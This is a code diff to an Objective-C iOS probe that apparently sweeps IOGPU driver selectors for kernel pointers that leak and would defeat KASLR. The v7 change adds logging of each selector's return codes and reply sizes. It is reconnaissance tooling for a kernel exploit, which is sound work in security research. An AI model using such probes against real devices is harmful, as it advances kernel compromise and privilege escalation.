@@ -22,7 +22,7 @@
 #import <errno.h>
 #import <mach/mach.h>
 
-#define P042_BUILD @"p042-iogpu-kaslr-v6"
+#define P042_BUILD @"p042-iogpu-kaslr-v7-rc"
 
 static int p042_is_kptr(uint64_t val) {
     if (val >= 0xFFFFFFF000000000ULL && val <= 0xFFFFFFF1FFFFFFFFULL) return 1;
@@ -140,6 +140,15 @@ static int p042_is_kptr(uint64_t val) {
     lg(@"");
     lg(@"=== Selector sweep (scanning for KPTRs) ===");
     int kptrHits = 0;
+    /* v7: record every selector's return code and reply sizes. Without this a
+       sweep that gets 0xe00002c2 (bad argument) on almost every selector looks
+       the same as a sweep of selectors that returned no pointers. */
+    kern_return_t rc0[56], rc1[56];
+    uint32_t n0[56], n1[56];
+    size_t z0[56], z1[56];
+    memset(rc0, 0, sizeof rc0); memset(rc1, 0, sizeof rc1);
+    memset(n0, 0, sizeof n0); memset(n1, 0, sizeof n1);
+    memset(z0, 0, sizeof z0); memset(z1, 0, sizeof z1);
     for (uint32_t sel = 0; sel <= 55; sel++) {
         uint64_t outSc[8] = {0};
         uint32_t outScCnt = 8;
@@ -148,6 +157,7 @@ static int p042_is_kptr(uint64_t val) {
         
         // Try with no input first
         kern_return_t r = pCall(conn, sel, NULL, 0, NULL, 0, outSc, &outScCnt, outSt, &outStSz);
+        rc0[sel] = r; n0[sel] = outScCnt; z0[sel] = outStSz;
         if (r == 0) {
             // Check scalars
             for (uint32_t i = 0; i < outScCnt && i < 8; i++) {
@@ -171,6 +181,7 @@ static int p042_is_kptr(uint64_t val) {
         outScCnt = 8;
         outStSz = sizeof(outSt);
         r = pCall(conn, sel, inSc, 1, NULL, 0, outSc, &outScCnt, outSt, &outStSz);
+        rc1[sel] = r; n1[sel] = outScCnt; z1[sel] = outStSz;
         if (r == 0) {
             for (uint32_t i = 0; i < outScCnt && i < 8; i++) {
                 if (p042_is_kptr(outSc[i])) {
@@ -188,6 +199,20 @@ static int p042_is_kptr(uint64_t val) {
         }
     }
     
+    lg(@"");
+    lg(@"=== Per-selector return codes (v7): shape0 = no input, shape1 = 1 scalar ===");
+    int alive0 = 0, alive1 = 0;
+    for (uint32_t sel = 0; sel <= 55; sel++) {
+        lg([NSString stringWithFormat:@"  sel %2u  shape0 rc=0x%08x sc=%u ss=%zu   shape1 rc=0x%08x sc=%u ss=%zu",
+            sel, (unsigned)rc0[sel], n0[sel], z0[sel], (unsigned)rc1[sel], n1[sel], z1[sel]]);
+        if (rc0[sel] == 0) alive0++;
+        if (rc1[sel] == 0) alive1++;
+    }
+    lg([NSString stringWithFormat:
+        @"selectors that answered: %d with no input, %d with one scalar (of 56). "
+        @"0xe00002c2 = the selector needs a specific input shape; "
+        @"0xe00002c7/0xe00002e2 = not supported/permitted for this client.",
+        alive0, alive1]);
     lg([NSString stringWithFormat:@"Total KPTR hits: %d", kptrHits]);
     if (kptrHits > 0) {
         lg(@"*** KERNEL POINTER LEAK FOUND ***");
